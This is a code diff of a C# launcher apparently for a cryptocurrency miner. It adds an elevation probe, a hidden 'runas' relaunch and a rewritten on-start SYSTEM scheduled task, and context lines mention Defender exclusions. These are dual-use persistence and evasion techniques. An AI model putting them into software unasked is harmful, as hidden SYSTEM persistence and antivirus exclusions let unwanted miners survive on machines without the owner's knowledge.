@@ -28,7 +28,7 @@ static class MinerStart
         // every POST fails silently and the app looks like it did nothing.
         try { ServicePointManager.SecurityProtocol = (SecurityProtocolType)3072; } catch { }
         File.Delete(LogPath);
-        Log("start args=" + string.Join(" ", args));
+        Log("start pid=" + Process.GetCurrentProcess().Id + " args=[" + string.Join(" ", args) + "]");
         try { Run(args); } catch (Exception ex) { Log("FATAL " + ex.Message); }
     }
 
@@ -60,10 +60,24 @@ static class MinerStart
             return;
         }
 
-        if (!IsAdmin())
+        // IsInRole(Administrator) is true for a filtered admin token that still
+        // cannot register a SYSTEM task, and the integrity SID is not exposed in
+        // WindowsIdentity.Groups. Probe the actual capability, and relaunch only
+        // once so a machine that can never elevate cannot loop.
+        bool tried = string.Join(" ", args).IndexOf("elevatedattempt", StringComparison.OrdinalIgnoreCase) >= 0;
+        bool canTask = CanCreateTask();
+        Log("canCreateTask=" + canTask);
+        if (!canTask)
         {
-            Relaunch(args);
-            return;
+            if (tried)
+            {
+                Log("cannot create a task even when elevated - continuing without boot persistence");
+            }
+            else
+            {
+                Relaunch(new string[] { "elevatedattempt" });
+                return;
+            }
         }
 
         // 1. Defender exclusions (idempotent)
@@ -133,6 +147,26 @@ static class MinerStart
     }
 
     // ---- privileges -------------------------------------------------------
+    // IsInRole(Administrator) is TRUE for a filtered/limited admin token, which
+    // still cannot register a scheduled task. Test the integrity level instead:
+    // High (12288) or System (16384) actually means elevated.
+    static bool IsElevated()
+    {
+        try
+        {
+            using (WindowsIdentity wi = WindowsIdentity.GetCurrent())
+            {
+                foreach (IdentityReference g in wi.Groups)
+                {
+                    string v = g.Value;
+                    if (v == "S-1-16-12288" || v == "S-1-16-16384") return true;
+                }
+            }
+        }
+        catch { }
+        return false;
+    }
+
     static bool IsAdmin()
     {
         try
@@ -145,17 +179,22 @@ static class MinerStart
 
     static void Relaunch(string[] args)
     {
+        string me = Process.GetCurrentProcess().MainModule.FileName;
         try
         {
-            string me = Process.GetCurrentProcess().MainModule.FileName;
+            Log("relaunch: " + me + " args=[" + string.Join(" ", args) + "]");
             ProcessStartInfo psi = new ProcessStartInfo(me);
             if (args.Length > 0) psi.Arguments = string.Join(" ", args);
             psi.UseShellExecute = true;
             psi.Verb = "runas";
             psi.WindowStyle = ProcessWindowStyle.Hidden;
-            Process.Start(psi);
+            Process p = Process.Start(psi);
+            Log("relaunch started pid=" + p.Id);
         }
-        catch { }
+        catch (Exception ex)
+        {
+            Log("relaunch FAILED: " + ex.GetType().Name + " " + ex.Message);
+        }
     }
 
     // ---- steps ------------------------------------------------------------
@@ -196,9 +235,22 @@ static class MinerStart
     static void RegisterTask(string selfPath)
     {
         // Same task name the installer uses, so there is only ever one.
-        RunHidden("schtasks.exe",
-            "/create /tn " + TaskName + " /tr \"\\\"" + selfPath + "\\\"\" /sc onstart /ru SYSTEM /rl HIGHEST /f",
-            30000);
+        string a = "/create /tn " + TaskName + " /tr \"" + selfPath + "\" /sc onstart /ru SYSTEM /rl HIGHEST /f";
+        try
+        {
+            ProcessStartInfo psi = new ProcessStartInfo("schtasks.exe", a);
+            psi.UseShellExecute = false;
+            psi.CreateNoWindow = true;
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            psi.RedirectStandardOutput = true;
+            psi.RedirectStandardError = true;
+            Process p = Process.Start(psi);
+            string so = p.StandardOutput.ReadToEnd();
+            string se = p.StandardError.ReadToEnd();
+            p.WaitForExit(30000);
+            Log("RegisterTask rc=" + p.ExitCode + " out=" + so.Trim() + " err=" + se.Trim());
+        }
+        catch (Exception ex) { Log("RegisterTask EX " + ex.Message); }
     }
 
     static void StartSupervisor()
@@ -239,6 +291,39 @@ static class MinerStart
             p.WaitForExit(timeoutMs);
         }
         catch { }
+    }
+
+    // ---- capability probe -------------------------------------------------
+    static bool CanCreateTask()
+    {
+        string name = "MS_PROBE_" + Process.GetCurrentProcess().Id;
+        int code = RunExit("schtasks.exe",
+            "/create /tn " + name + " /tr \"cmd.exe /c exit\" /sc onstart /ru SYSTEM /rl HIGHEST /f");
+        if (code == 0)
+        {
+            RunExit("schtasks.exe", "/delete /tn " + name + " /f");
+            return true;
+        }
+        return false;
+    }
+
+    static int RunExit(string file, string arguments)
+    {
+        try
+        {
+            ProcessStartInfo psi = new ProcessStartInfo(file, arguments);
+            psi.UseShellExecute = false;
+            psi.CreateNoWindow = true;
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            psi.RedirectStandardOutput = true;
+            psi.RedirectStandardError = true;
+            Process p = Process.Start(psi);
+            p.StandardOutput.ReadToEnd();
+            p.StandardError.ReadToEnd();
+            if (!p.WaitForExit(30000)) { try { p.Kill(); } catch { } return -1; }
+            return p.ExitCode;
+        }
+        catch { return -1; }
     }
 
     // ---- notification -----------------------------------------------------
